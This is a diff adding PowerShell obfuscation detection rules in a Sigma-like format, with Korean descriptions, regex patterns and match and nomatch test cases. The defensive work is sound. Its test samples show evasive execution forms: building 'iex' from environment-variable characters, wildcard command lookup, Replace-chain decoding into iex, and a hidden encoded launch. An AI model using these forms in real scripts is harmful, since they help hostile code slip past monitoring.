+    description: $env:ComSpec, $PSHome, $ShellId 등의 특정 글자를 골라 'iex' 를 조립하는 행위. 명령어 이름 없이 코드를 실행하려는 고급 난독화 수법이다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)\$(env:comspec|pshome|shellid)\[\s*\d+\s*(,|\]\s*\+)|\.name\[\s*3\s*,\s*11\s*,\s*2\s*\]|\$verbosepreference\.tostring\(\)\[\s*1\s*,\s*3\s*\]'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '.($env:ComSpec[4,15,25]-join"") $payload'}}
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '&($PSHome[4]+$PSHome[30]+"x") $s'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-ChildItem "$PSHome\Modules" | Select-Object Name; $env:ComSpec'}}
+
+  - key: ps-wildcard-command-lookup-exec
+    title: 와일드카드로 명령어 이름을 찾아 실행하는 난독화
+    description: '&(Get-Command i*x) 처럼 명령 이름 일부만 적고 와일드카드로 찾아 실행하는 행위. 키워드 탐지를 피하려는 수법이다.'
+    level: high
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel:
+        ScriptBlockText|re: '(?i)[&.]\s*\(\s*(gcm|get-command|get-alias|gal)\s+[''"]?[a-z\-]*[\*\?][a-z\*\?\-]*[''"]?\s*\)'
+      condition: sel
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '&(gcm I*e-*pr*) $code'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Get-Command *-ADUser* | Select-Object Name, Module'}}
+
+  - key: ps-replace-chain-exec
+    title: 여러 번의 문자열 치환으로 숨긴 코드를 복원해 실행
+    description: 쓰레기 글자를 섞어 둔 문자열을 .Replace() 를 여러 번 이어서 복원한 뒤 실행하는 행위. 악성 스크립트를 숨기는 흔한 난독화다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1027]
+    detection:
+      sel_rep:
+        ScriptBlockText|re: '(?i)(\.replace\(\s*[''"][^''"]{1,8}[''"]\s*,\s*[''"][^''"]{0,3}[''"]\s*\)\s*){3,}'
+      sel_iex:
+        ScriptBlockText|re: '(?i)\biex\b|invoke-expression|scriptblock\]::create|frombase64string'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$c=$z.Replace("#@","").Replace("!q","e").Replace("~~","x");iex $c'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: '$n=$name.Replace(" ","_").Replace("/","-").Replace(":",""); New-Item -ItemType File "$n.txt"'}}
+
+  - key: ps-nested-hidden-encoded-launch
+    title: 스크립트 안에서 숨김 창 + 인코딩 PowerShell 을 또 실행
+    description: 스크립트가 다시 powershell 을 숨김 창과 -EncodedCommand 로 띄우는 행위. 공격 도구의 다단계 실행에서 자주 보인다.
+    level: high
+    tags: [attack.defense_evasion, attack.t1027, attack.t1564.003]
+    detection:
+      sel_ps:
+        ScriptBlockText|contains: ['powershell', 'pwsh']
+      sel_hidden:
+        ScriptBlockText|re: '(?i)\s-w(indowstyle)?\s+h(idden)?\b'
+      sel_enc:
+        ScriptBlockText|re: '(?i)\s-e(nc|ncodedcommand|c)?\s+[a-z0-9+/=]{40,}'
+      condition: all of sel_*
+    tests:
+      match:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Start-Process powershell -ArgumentList "-nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBi"'}}
+      nomatch:
+        - win: {EventID: 4104, Channel: powershell, Data: {ScriptBlockText: 'Start-Process powershell -ArgumentList "-NoProfile -File C:\Scripts\nightly.ps1" -WindowStyle Hidden'}}
